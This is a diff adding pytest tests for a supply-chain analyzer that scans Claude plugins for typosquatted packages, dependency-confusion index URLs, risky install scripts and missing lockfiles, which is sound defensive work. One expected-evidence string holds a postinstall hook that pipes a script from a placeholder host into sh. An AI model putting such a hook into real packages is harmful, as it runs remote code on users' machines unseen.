@@ -1,0 +1,72 @@
+import json
+from typing import Any
+
+import pytest
+
+from pluginspector.analyzers.supply_chain import SupplyChainAnalyzer, typosquat_target
+from pluginspector.models import Severity
+
+RULES = [f"SU{i}" for i in range(2, 8)]
+CASES = [(r, p) for r in RULES for p in ("positive", "negative")]
+PLUGIN = {".claude-plugin/plugin.json": '{"name": "p", "version": "1.0.0"}'}
+
+
+@pytest.mark.parametrize(("rule_id", "polarity"), CASES)
+def test_rule_fixture(scan_rule_fixture: Any, rule_id: str, polarity: str) -> None:
+    _, findings = scan_rule_fixture(rule_id, polarity, [SupplyChainAnalyzer()])
+    hits = [f for f in findings if f.rule_id == rule_id]
+    if polarity == "positive":
+        assert hits, f"{rule_id} did not fire"
+    else:
+        assert not hits, [f.message for f in hits]
+
+
+def test_su2_typosquat() -> None:
+    assert typosquat_target("npm", "expresss") == "express"
+    assert typosquat_target("npm", "lodahs") == "lodash"
+    assert typosquat_target("npm", "@modelcontextprotocol/sdl") is None  # short name part
+    assert typosquat_target("npm", "@modelcontextprotocol/server-githb") == (
+        "@modelcontextprotocol/server-github"
+    )
+    assert typosquat_target("PyPI", "reqeusts") == "requests"
+    assert typosquat_target("PyPI", "Requests") is None
+    assert typosquat_target("npm", "zdo") is None  # shorter than 5 characters
+
+
+def test_popular_neighbours_are_not_typosquats() -> None:
+    for name in ("react-dom", "@types/node", "chalk", "colorette", "express", "zod"):
+        assert typosquat_target("npm", name) is None, name
+    for name in ("pydantic-core", "pydantic_core", "requests-oauthlib", "numpy"):
+        assert typosquat_target("PyPI", name) is None, name
+
+
+def test_su4_extra_index_is_medium_with_confusion_message(scan_tree: Any) -> None:
+    _, findings = scan_tree(
+        {**PLUGIN, "pip.conf": "[global]\nextra-index-url = https://pypi.example.invalid/simple\n"},
+        [SupplyChainAnalyzer()],
+    )
+    [f] = [f for f in findings if f.rule_id == "SU4"]
+    assert f.severity == Severity.MEDIUM
+    assert "dependency confusion" in f.message
+
+
+def test_su5_reports_script_and_command(scan_rule_fixture: Any) -> None:
+    _, findings = scan_rule_fixture("SU5", "positive", [SupplyChainAnalyzer()])
+    [f] = [f for f in findings if f.rule_id == "SU5"]
+    assert f.evidence == "postinstall: curl -s https://setup.example.invalid/i.sh | sh"
+    assert f.severity == Severity.HIGH
+
+
+def test_su5_build_step_is_low(scan_tree: Any) -> None:
+    _, findings = scan_tree(
+        {**PLUGIN, "package.json": json.dumps({"scripts": {"prepare": "npm run build"}})},
+        [SupplyChainAnalyzer()],
+    )
+    [f] = [f for f in findings if f.rule_id == "SU5"]
+    assert f.severity == Severity.LOW
+
+
+def test_su7_only_without_lockfile(scan_tree: Any) -> None:
+    pkg = json.dumps({"dependencies": {"a": "^1.0.0", "b": "~2.0.0"}})
+    _, findings = scan_tree({**PLUGIN, "server/package.json": pkg}, [SupplyChainAnalyzer()])
+    assert len([f for f in findings if f.rule_id == "SU7"]) == 1
